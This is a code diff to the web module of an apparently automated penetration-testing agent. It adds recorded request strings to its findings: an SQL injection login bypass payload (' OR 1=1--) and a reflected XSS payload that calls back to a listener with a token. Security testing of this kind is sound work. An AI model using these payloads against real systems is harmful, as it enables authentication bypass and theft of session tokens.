@@ -9,7 +9,7 @@ from urllib.parse import quote
 from agent.findings import Finding
 from agent.modules.base import AttackModule, Context
 from agent.verifier import verify_sqli_boolean
-from agent.browser import verify_xss
+from agent.browser import verify_xss, xss_payload
 
 
 class WebModule(AttackModule):
@@ -42,6 +42,7 @@ class WebModule(AttackModule):
             "TRUE", "FALSE",
             baseline_marker='"token"',              # a JWT is returned on success
         )
+        result.details["request"] = 'POST /rest/user/login {"email": "\' OR 1=1--", "password": "x"}'
         return [Finding(
             title="SQL injection in login bypasses authentication",
             module=self.name, target_asset=ctx.target_asset,
@@ -55,6 +56,7 @@ class WebModule(AttackModule):
         def inject(payload):
             return f"{ctx.base_url}/#/search?q={quote(payload)}"
         result = verify_xss(ctx.base_url, ctx.listener, inject)
+        result.details["request"] = f"GET /#/search?q={xss_payload(ctx.listener.callback_url('TOKEN'))}"
         return [Finding(
             title="Reflected XSS in product search",
             module=self.name, target_asset=ctx.target_asset,
